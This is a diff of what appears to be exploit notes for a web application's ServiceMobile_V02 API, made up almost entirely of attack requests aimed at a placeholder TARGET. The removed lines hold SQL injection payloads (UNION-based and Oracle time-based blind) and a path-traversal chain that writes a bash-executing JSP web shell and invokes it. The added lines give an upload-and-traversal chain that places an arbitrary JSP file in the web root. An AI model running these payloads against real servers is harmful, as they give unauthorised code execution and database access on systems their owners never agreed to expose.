@@ -1,42 +1,27 @@
-data={"sysCode":"('X')+UNION+SELECT+(SELECT+SYS_CONTEXT('USERENV','DB_NAME')+FROM+dual),1,1+FROM+vhr_org+vhr,user_role+u+WHERE+1=1"}&isSecurity=0
-
-
-=(CASE WHEN ((select banner from v$version)='Oracle Database 19c Enterprise Edition Release 19.0.0.0.0 - Production') THEN DBMS_PIPE.RECEIVE_MESSAGE('a',5) ELSE 2 END)
-
-
-RCE:
-
-POST /ServiceMobile_V02/resources/wopi/generate-online-editor-url HTTP/1.1
+POST /ServiceMobile_V02/resources/Files/UploadTmpFile HTTP/1.1
 Host: TARGET
-Content-Type: application/json
-Cookie: JSESSIONID=<session_cookie>
-Authorization: Bearer <jwt_token>
+Cookie: JSESSIONID=<session-hop-le>
+Content-Type: multipart/form-data; boundary=----WebKitFormBoundary7MA4YWxk
 
-{
-  "filePath": "../../../../usr/local/tomcat/webapps/ROOT/test.jsp",
-  "storage": "ATTACH_STORAGE",
-  "isLocal": true,
-  "fileName": "test.jsp",
-  "textId": null,
-  "documentId": null,
-  "attachId": null
-}
+------WebKitFormBoundary7MA4YWxk
+Content-Disposition: form-data; name="data"
 
-POST /ServiceMobile_V02/resources/wopi/files/<ENCRYPTED_FILE_INFO>/contents?access_token=<AES_KEY_REPLACED> HTTP/1.1
-Host: TARGET
+{"type":"5"}
+------WebKitFormBoundary7MA4YWxk
+Content-Disposition: form-data; name="file"; filename="hello.jsp"
 Content-Type: application/octet-stream
-Content-Length: content_length
 
-<%@ page import="java.io.*" %>
-<%
-String cmd = request.getParameter("cmd");
-if (cmd != null) {
-  Process p = Runtime.getRuntime().exec(new String[]{"/bin/bash","-c",cmd});
-  BufferedReader br = new BufferedReader(new InputStreamReader(p.getInputStream()));
-  String line;
-  while ((line = br.readLine()) != null) out.println(line);
-}
-%>
+<html><body><h1>Hello from JSP</h1><p><%= new java.util.Date() %></p></body></html>
+------WebKitFormBoundary7MA4YWxk--
 
-GET /test.jsp?cmd=id HTTP/1.1
+
+POST /ServiceMobile_V02/resources/Files/downloadTmpFile HTTP/1.1
+Host: TARGET
+Cookie: JSESSIONID=<session-hop-le>
+Content-Type: application/x-www-form-urlencoded
+
+data={"fileName":"/../../webapps/ROOT/hello.jsp","filePath":"<attachment-tu-buoc-1>","storage":"<storage-tu-buoc-1>","type":"5"}
+
+
+GET /hello.jsp HTTP/1.1
 Host: TARGET
